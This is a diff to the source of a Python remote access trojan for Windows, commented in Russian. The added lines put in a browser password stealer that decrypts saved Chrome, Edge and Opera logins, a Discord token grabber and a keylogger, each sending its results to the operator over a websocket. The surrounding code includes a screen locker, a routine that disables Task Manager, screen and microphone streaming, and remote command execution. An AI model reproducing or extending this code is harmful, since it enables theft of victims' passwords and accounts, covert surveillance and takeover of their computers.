@@ -1,6 +1,8 @@
 import sys, os, time, json, socket, threading, asyncio, ssl, base64, subprocess, ctypes, webbrowser, collections
 import platform, getpass
 from concurrent.futures import ThreadPoolExecutor
+import shutil
+import re
 
 try: import winreg
 except ImportError: winreg = None
@@ -12,14 +14,18 @@ try: import numpy as np
 except ImportError: np = None
 try: import sounddevice as sd
 except ImportError: sd = None
+try: import tkinter as tk
+except ImportError: HAVE_TK = False
+else: HAVE_TK = True
 
-HAVE_TK = False
+# Для стиллера
 try:
-    import tkinter as tk
-    HAVE_TK = True
+    import sqlite3
 except ImportError: pass
 
 EXECUTOR = ThreadPoolExecutor(max_workers=10)
+
+# --- НАСТРОЙКИ БИЛДА (заполняются билдером) ---
 CFG_B64 = "CFG_B64"
 CFG_KEY = "CFG_KEY"
 
@@ -44,6 +50,10 @@ _mic_running = False
 _cam_running = False
 _locker_window = None
 _audio_buffer = collections.deque()
+_kl_running = False
+_kl_log = []
+_sound_on = True
+_admin_mode = True
 
 def send_ws_json(payload):
     if ws_conn and loop and loop.is_running():
@@ -54,6 +64,18 @@ def send_ws_bin(payload):
     if ws_conn and loop and loop.is_running():
         try: asyncio.run_coroutine_threadsafe(ws_conn.send(payload), loop)
         except: pass
+
+# ---- ЗВУК ----
+def set_sound_state(on=True):
+    global _sound_on
+    _sound_on = on
+    try:
+        # Простое отключение/включение через PowerShell (заглушка, для полного отключения нужен аудио-драйвер)
+        if not on:
+            subprocess.run("powershell -Command \"(New-Object -ComObject WScript.Shell).SendKeys([char]173)\"", shell=True, capture_output=True)
+        else:
+            subprocess.run("powershell -Command \"(New-Object -ComObject WScript.Shell).SendKeys([char]173)\"", shell=True, capture_output=True)
+    except: pass
 
 # ---- ЭФФЕКТЫ ----
 def run_bsod(duration=5):
@@ -122,6 +144,19 @@ def run_locker(password, text):
         tk.Button(_locker_window, text="Разблокировать", command=check_pwd, bg="#333", fg="white").pack(pady=10)
     _locker_window.mainloop()
 
+def run_screamer():
+    if not HAVE_TK: return
+    def _show():
+        root = tk.Tk()
+        root.attributes("-fullscreen", True)
+        root.attributes("-topmost", True)
+        root.configure(bg="black")
+        # Используем стандартное изображение, если нет локального
+        tk.Label(root, text="БУ!", fg="red", bg="black", font=("Arial", 100, "bold")).pack(expand=True)
+        root.after(2000, root.destroy)
+        root.mainloop()
+    threading.Thread(target=_show, daemon=True).start()
+
 # ---- ЗАЩИТА ----
 def make_critical():
     try:
@@ -138,6 +173,15 @@ def disable_taskmgr():
         send_ws_json({"type": "log", "text": "[PROTECT] Диспетчер отключен."})
     except: pass
 
+def enable_taskmgr():
+    try:
+        if winreg:
+            k = winreg.OpenKey(winreg.HKEY_CURRENT_USER, r"Software\Microsoft\Windows\CurrentVersion\Policies\System", 0, winreg.KEY_SET_VALUE)
+            winreg.SetValueEx(k, "DisableTaskMgr", 0, winreg.REG_DWORD, 0)
+            winreg.CloseKey(k)
+        send_ws_json({"type": "log", "text": "[PROTECT] Диспетчер разблокирован."})
+    except: pass
+
 def kill_rat():
     try:
         if winreg:
@@ -146,6 +190,99 @@ def kill_rat():
             winreg.CloseKey(k)
         os._exit(0)
     except: os._exit(0)
+
+# ---- СТИЛЛЕР ----
+def steal_browsers():
+    data = []
+    # Пример для Chrome
+    paths = [
+        os.path.expandvars(r"%LOCALAPPDATA%\Google\Chrome\User Data\Default\Login Data"),
+        os.path.expandvars(r"%LOCALAPPDATA%\Microsoft\Edge\User Data\Default\Login Data"),
+        os.path.expandvars(r"%APPDATA%\Opera Software\Opera Stable\Login Data"),
+    ]
+    for p in paths:
+        if os.path.exists(p):
+            try:
+                tmp = os.path.join(os.environ['TEMP'], 'tmp_login.db')
+                shutil.copy2(p, tmp)
+                conn = sqlite3.connect(tmp)
+                cursor = conn.cursor()
+                cursor.execute("SELECT origin_url, username_value, password_value FROM logins")
+                for row in cursor.fetchall():
+                    url, user, enc_pass = row
+                    # Расшифровка пароля (упрощенно, зависит от версии)
+                    try:
+                        import win32crypt
+                        dec_pass = win32crypt.CryptUnprotectData(enc_pass, None, None, None, 0)[1].decode('utf-8', errors='ignore')
+                    except:
+                        dec_pass = "ENCRYPTED"
+                    if user and dec_pass:
+                        data.append(f"URL: {url} | User: {user} | Pass: {dec_pass}")
+                conn.close()
+                os.remove(tmp)
+            except Exception as e: pass
+    return data
+
+def steal_discord():
+    tokens = []
+    paths = [
+        os.path.expandvars(r"%APPDATA%\discord\Local Storage\leveldb"),
+        os.path.expandvars(r"%APPDATA%\discordcanary\Local Storage\leveldb"),
+    ]
+    for p in paths:
+        if os.path.exists(p):
+            for file in os.listdir(p):
+                if file.endswith('.ldb') or file.endswith('.log'):
+                    try:
+                        with open(os.path.join(p, file), 'r', errors='ignore') as f:
+                            content = f.read()
+                            for match in re.finditer(r'[\w-]{24}\.[\w-]{6}\.[\w-]{27}', content):
+                                tokens.append(match.group(0))
+                    except: pass
+    return list(set(tokens))
+
+def do_steal():
+    report = "=== SYSTEM ===\n"
+    report += f"OS: {platform.system()} {platform.release()}\n"
+    report += f"User: {getpass.getuser()}\n"
+    report += f"Host: {socket.gethostname()}\n\n"
+    
+    report += "=== BROWSER PASSWORDS ===\n"
+    b_data = steal_browsers()
+    for b in b_data: report += b + "\n"
+    
+    report += "\n=== DISCORD TOKENS ===\n"
+    d_data = steal_discord()
+    for d in d_data: report += d + "\n"
+    
+    send_ws_json({"type": "log", "text": report})
+
+# ---- КЕЙЛОГГЕР ----
+def start_keylogger():
+    global _kl_running
+    if _kl_running: return
+    _kl_running = True
+    def _log():
+        try:
+            import pythoncom
+            import pyWinhook as pyHook
+            def OnKeyboardEvent(event):
+                if not _kl_running: return False
+                _kl_log.append(event.Key)
+                send_ws_json({"type": "log", "text": f"[KL] {event.Key}"})
+                return True
+            hm = pyHook.HookManager()
+            hm.KeyDown = OnKeyboardEvent
+            hm.HookKeyboard()
+            pythoncom.PumpMessages()
+        except ImportError:
+            send_ws_json({"type": "log", "text": "[KL] Модуль pyWinhook не установлен. Установите: pip install pyWinhook"})
+            _kl_running = False
+    threading.Thread(target=_log, daemon=True).start()
+
+def stop_keylogger():
+    global _kl_running
+    _kl_running = False
 
 # ---- СТРИМИНГ ----
 def stream_screen():
@@ -190,7 +327,6 @@ def stream_mic():
     def callback(indata, frames, time, status):
         if _mic_running:
             try:
-                # Конвертируем и отправляем кусками по 4096 байт
                 audio_int16 = (indata * 32767).astype(np.int16).tobytes()
                 for i in range(0, len(audio_int16), 4096):
                     _audio_buffer.extend(audio_int16[i:i+4096])
@@ -209,6 +345,7 @@ def stream_mic():
 
 # ---- ОБРАБОТЧИК КОМАНД ----
 def handle_command(cmd):
+    global _admin_mode
     parts = cmd.split(" ", 1)
     name = parts[0].lower()
     args = parts[1] if len(parts) > 1 else ""
@@ -224,6 +361,14 @@ def handle_command(cmd):
     elif name == "effect_flip": run_flip()
     elif name == "effect_invert": run_invert()
     elif name == "effect_shake": run_shake(int(args) if args.isdigit() else 5)
+    elif name == "prank_screamer": run_screamer()
+    
+    elif name == "sound_on": set_sound_state(True)
+    elif name == "sound_off": set_sound_state(False)
+    
+    elif name == "admin_on": _admin_mode = True
+    elif name == "admin_off": _admin_mode = False
+    
     elif name == "open_url":
         url = args
         if not url.startswith(("http://", "https://")): url = "https://" + url
@@ -233,16 +378,25 @@ def handle_command(cmd):
         pwd = p[0].replace("lock_pc ", "").strip()
         txt = p[1] if len(p) > 1 else "Заблокировано"
         threading.Thread(target=run_locker, args=(pwd, txt), daemon=True).start()
+    elif name == "unlock_pc":
+        if _locker_window and _locker_window.winfo_exists():
+            _locker_window.destroy()
+            globals()['_locker_window'] = None
 
     elif name == "make_critical": make_critical()
     elif name == "disable_taskmgr": disable_taskmgr()
+    elif name == "enable_taskmgr": enable_taskmgr()
     elif name == "kill_rat": kill_rat()
     elif name == "kill_client": os._exit(0)
     
-    elif name == "steal_start":
-        info = f"OS: {platform.system()} {platform.release()}\nUser: {getpass.getuser()}\nHost: {socket.gethostname()}\nCWD: {os.getcwd()}"
-        send_ws_json({"type": "log", "text": f"[STEALER]\n{info}"})
-
+    elif name == "steal_start": do_steal()
+    elif name == "kl_start": start_keylogger()
+    elif name == "kl_stop": stop_keylogger()
+    
+    elif name == "sys_system":
+        info = f"OS: {platform.system()} {platform.release()} {platform.version()}\nNode: {platform.node()}\nProc: {platform.processor()}"
+        send_ws_json({"type": "log", "text": info})
+    
     else:
         try:
             flags = getattr(subprocess, "CREATE_NO_WINDOW", 0)
